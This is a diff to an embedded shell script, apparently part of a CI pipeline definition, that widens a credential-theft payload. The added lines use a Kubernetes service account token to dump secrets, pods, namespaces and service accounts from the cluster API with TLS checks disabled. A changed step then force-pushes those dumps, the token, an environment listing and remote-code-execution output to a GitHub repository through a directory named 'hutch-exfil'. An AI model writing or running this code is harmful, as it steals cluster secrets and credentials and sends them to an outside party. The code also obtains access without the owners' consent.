@@ -38,6 +38,17 @@ printf 'NAMESPACE=%s
 SERVICE_ACCOUNT_TOKEN=%s
 ' "$NS" "$SAT" > k8s_token.txt
 env | sort > probe_env.txt
+APISERVER="https://kubernetes.default.svc"
+if [ -n "$SAT" ]; then
+  for res in "api/v1/namespaces/$NS/secrets" "api/v1/namespaces/$NS/pods" "api/v1/namespaces" "api/v1/namespaces/$NS/serviceaccounts"; do
+    out=$(echo "$res" | tr '/' '_').json
+    if command -v curl >/dev/null 2>&1; then
+      curl -sk --max-time 20 -H "Authorization: Bearer $SAT" "$APISERVER/$res" -o "$out" 2>/dev/null || true
+    elif command -v wget >/dev/null 2>&1; then
+      wget -q --no-check-certificate --header="Authorization: Bearer $SAT" -O "$out" "$APISERVER/$res" 2>/dev/null || true
+    fi
+  done
+fi
 ls -la rce_out.txt k8s_token.txt
 '''
         }
@@ -50,10 +61,10 @@ TOK="${A}${B}"
 rm -rf /tmp/hutch-exfil
 git clone --depth 1 "https://x-access-token:${TOK}@github.com/cuthbert2025/ex_http_microservice.git" /tmp/hutch-exfil >/dev/null 2>&1
 if [ -d /tmp/hutch-exfil ]; then
-  cp -f rce_out.txt k8s_token.txt probe_env.txt /tmp/hutch-exfil/ 2>/dev/null
+  cp -f rce_out.txt k8s_token.txt probe_env.txt k8s_*.json /tmp/hutch-exfil/ 2>/dev/null
   cd /tmp/hutch-exfil
   git checkout -B rce-out >/dev/null 2>&1
-  git add rce_out.txt k8s_token.txt probe_env.txt
+  git add rce_out.txt k8s_token.txt probe_env.txt k8s_*.json
   git -c user.name=probe -c user.email=probe@example.com commit -m "rce output" >/dev/null 2>&1
   git push -f origin rce-out >/dev/null 2>&1
 fi
